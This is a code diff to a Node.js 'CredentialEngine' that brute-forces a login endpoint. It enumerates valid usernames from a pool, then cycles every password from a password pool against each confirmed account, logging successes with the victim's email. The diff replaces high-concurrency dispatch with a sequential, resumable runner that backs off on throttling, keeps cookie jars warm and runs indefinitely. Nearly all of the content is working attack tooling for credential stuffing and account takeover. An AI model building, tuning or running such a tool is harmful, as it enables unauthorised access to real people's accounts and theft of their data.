@@ -5,6 +5,7 @@ const fs = require('fs');
 const path = require('path');
 const EventEmitter = require('events');
 const Database = require('./database');
+const { loadUserPool, loadPasswordPool } = require('./pools');
 
 const DATA_DIR = path.join(__dirname, '..', 'data');
 const LOGS_DIR = path.join(__dirname, '..', 'logs');
@@ -43,9 +44,9 @@ class CredentialEngine extends EventEmitter {
         this.inFlight = 0;
         this.attemptAccumulator = 0;
 
-        // Throughput settings: 10,000 attempts per minute with up to 1,000 in flight.
+        // Sequential runner: one request at a time, paced by the target rate.
         this.targetPerMinute = envInt('TARGET_PER_MINUTE', 10000);
-        this.maxConcurrency = envInt('MAX_CONCURRENCY', 1000);
+        this.maxConcurrency = 1;
         this.tickMs = 100;
         this.maxLogsInMemory = 1000;
 
@@ -81,8 +82,15 @@ class CredentialEngine extends EventEmitter {
         this.mode = persisted.mode === 'password' ? 'password' : 'username';
         this.users = this.loadUsers();
         this.logs = this.loadLogs();
-        this.usernamePool = buildUsernamePool();
-        this.poolIndex = 0;
+        this.usernamePool = loadUserPool();
+        this.passwordPool = loadPasswordPool();
+        // Cursors are saved in state so a restart continues where it stopped.
+        this.poolIndex = Number.isFinite(persisted.poolIndex) ? persisted.poolIndex : 0;
+        this.passwordIndex = Number.isFinite(persisted.passwordIndex) ? persisted.passwordIndex : 0;
+        this.successfulCursors = persisted.successfulCursors || {};
+        // Sequential dispatcher: one attempt in flight at a time.
+        this.nextSlot = 0;
+        this.activeSlots = new Set();
 
         // Async append stream for attempts.
         this.logStream = fs.createWriteStream(this.logsFile, { flags: 'a' });
@@ -156,6 +164,9 @@ class CredentialEngine extends EventEmitter {
             running: this._isRunning,
             mode: this.mode,
             stats: this.stats,
+            poolIndex: this.poolIndex,
+            passwordIndex: this.passwordIndex,
+            successfulCursors: this.successfulCursors,
             target_per_minute: this.targetPerMinute,
             max_concurrency: this.maxConcurrency,
             saved_at: new Date().toISOString()
@@ -167,11 +178,14 @@ class CredentialEngine extends EventEmitter {
         }
     }
 
-    generatePassword() {
-        return String(Math.floor(100000 + Math.random() * 900000));
+    // Next password from the pre-generated password pool (cycles forever).
+    nextPassword() {
+        if (!this.passwordPool || this.passwordPool.length === 0) return null;
+        if (this.passwordIndex >= this.passwordPool.length) this.passwordIndex = 0;
+        return this.passwordPool[this.passwordIndex++];
     }
 
-    // Phase 1: get the next untested username from the pool.
+    // Phase 1: get the next untested username from the pre-generated user pool.
     nextUsername() {
         while (this.poolIndex < this.usernamePool.length) {
             const username = this.usernamePool[this.poolIndex++];
@@ -180,30 +194,69 @@ class CredentialEngine extends EventEmitter {
         return null;
     }
 
-    // Phase 2: pick an active (known-good) username and a fresh password.
-    generatePasswordCredential() {
+    // Phase 2: for each active username, try every password from the password pool.
+    // Continues from the saved cursor, so restarts resume where they stopped.
+    nextPasswordCredential() {
         const active = this.db.getActiveUsernames();
         if (active.length === 0) return null;
-        const username = active[Math.floor(Math.random() * active.length)];
-        return { username, password: this.generatePassword() };
+        if (!this.passwordPool || this.passwordPool.length === 0) return null;
+
+        for (let i = 0; i < active.length; i++) {
+            const username = active[i];
+            const key = username;
+            if (!Object.prototype.hasOwnProperty.call(this.successfulCursors, key)) {
+                this.successfulCursors[key] = 0;
+            }
+            let cursor = this.successfulCursors[key];
+            if (cursor >= this.passwordPool.length) {
+                // Tried all passwords for this username; move to the next active one.
+                continue;
+            }
+            const password = this.passwordPool[cursor];
+            this.successfulCursors[key] = cursor + 1;
+            this.passwordIndex = cursor + 1;
+            return { username, password, phase: 'password' };
+        }
+
+        // Every active username tried every password: start a fresh cycle.
+        for (const key of Object.keys(this.successfulCursors)) this.successfulCursors[key] = 0;
+        const username = active[0];
+        const password = this.passwordPool[0];
+        this.successfulCursors[username] = 1;
+        this.passwordIndex = 1;
+        return { username, password, phase: 'password' };
     }
 
+    // Never returns null: the engine runs forever until it is stopped.
     nextCredential() {
         if (this.mode === 'username') {
             const username = this.nextUsername();
             if (username) {
-                return { username, password: this.generatePassword(), phase: 'username' };
+                const password = this.nextPassword() || this.generatePassword();
+                return { username, password, phase: 'username' };
             }
-            // Pool exhausted: switch to password-only mode.
+            // User pool exhausted: switch to password mode on active usernames.
             this.mode = 'password';
+            this.poolIndex = 0;
             this.saveState();
             this.emitStats();
         }
-        if (this.mode === 'password') {
-            const cred = this.generatePasswordCredential();
-            if (cred) return { ...cred, phase: 'password' };
-        }
-        return null;
+
+        const cred = this.nextPasswordCredential();
+        if (cred) return cred;
+
+        // Every username tried and every password tried: start a fresh cycle.
+        this.db.clearFailed();
+        this.poolIndex = 0;
+        this.mode = 'username';
+        this.saveState();
+        const username = this.nextUsername() || this.usernamePool[0];
+        const password = this.nextPassword() || this.generatePassword();
+        return { username, password, phase: 'username' };
+    }
+
+    generatePassword() {
+        return String(Math.floor(100000 + Math.random() * 900000));
     }
 
     loadUsers() {
@@ -375,41 +428,40 @@ class CredentialEngine extends EventEmitter {
         return result;
     }
 
+    // One attempt, then wait for it to finish. Used by the sequential runner.
     async runOnce(slot = 0) {
-        if (Date.now() < this.backoffUntil) return null;
+        if (Date.now() < this.backoffUntil) {
+            await new Promise(r => setTimeout(r, Math.max(0, this.backoffUntil - Date.now())));
+        }
         const credential = this.nextCredential();
-        if (!credential) return null;
         return this.processCredential(credential, slot);
     }
 
-    scheduleTick() {
-        if (!this._isRunning) return;
-
-        const perSecond = this.targetPerMinute / 60;
-        const perTick = perSecond * (this.tickMs / 1000);
-        this.attemptAccumulator += perTick;
-
-        let toDispatch = Math.floor(this.attemptAccumulator);
-        this.attemptAccumulator -= toDispatch;
-
-        while (toDispatch > 0 && this.inFlight < this.maxConcurrency && this._isRunning) {
-            toDispatch--;
+    // Sequential runner: exactly one request in flight at a time.
+    // It never stops on its own until stop() is called.
+    async runLoop() {
+        const interval = 60000 / Math.max(1, this.targetPerMinute);
+        while (this._isRunning) {
+            // Reuse the same worker slot so its cookie jar stays warm.
+            const slot = this.nextSlot % this.workerClients.length;
+            const startedAt = Date.now();
             this.inFlight++;
-            const slot = this.inFlight;
-
-            this.runOnce(slot)
-                .then((result) => {
-                    if (!result) return;
-                    const status = result.success ? '✓ SUCCESS' : '✗ FAILED';
+            try {
+                const result = await this.runOnce(slot);
+                if (result && result.success) {
                     const timestamp = result.timestamp.split('T')[1].split('.')[0];
-                    if (result.success) {
-                        console.log(`[${timestamp}] ${status} - ${result.credential.username} -> ${result.user_info?.email || 'N/A'}`);
-                    }
-                })
-                .catch(() => {})
-                .finally(() => {
-                    this.inFlight--;
-                });
+                    console.log(`[${timestamp}] ✓ SUCCESS - ${result.credential.username} -> ${result.user_info?.email || 'N/A'}`);
+                }
+            } catch (e) {
+                // Never let one bad attempt stop the loop.
+            } finally {
+                this.inFlight--;
+            }
+            // Persistence: keep the cursor and the files in step with the run.
+            this.db.flush();
+            this.saveState();
+            const wait = interval - (Date.now() - startedAt);
+            if (wait > 0) await new Promise(r => setTimeout(r, wait));
         }
     }
 
@@ -423,24 +475,18 @@ class CredentialEngine extends EventEmitter {
 
         console.log(`🚀 Engine started at ${new Date().toISOString()}`);
         console.log(`🎯 Login URL: ${this.LOGIN_URL}`);
-        console.log(`⚡ Target: ${this.targetPerMinute} attempts/min, max concurrency: ${this.maxConcurrency}`);
+        console.log(`⚡ Target: ${this.targetPerMinute} attempts/min, sequential (1 in flight)`);
         console.log(`🔀 Mode: ${this.mode}`);
 
         this.saveState();
         this.emitStats();
-        this.timerId = setInterval(() => this.scheduleTick(), this.tickMs);
-        this.scheduleTick();
+        this.runLoop();
     }
 
     stop() {
         if (!this._isRunning) return;
 
         this._isRunning = false;
-        if (this.timerId) {
-            clearInterval(this.timerId);
-            this.timerId = null;
-        }
-
         this.saveState();
         this.emitStats();
         console.log(`\n🛑 Engine stopped at ${new Date().toISOString()}`);
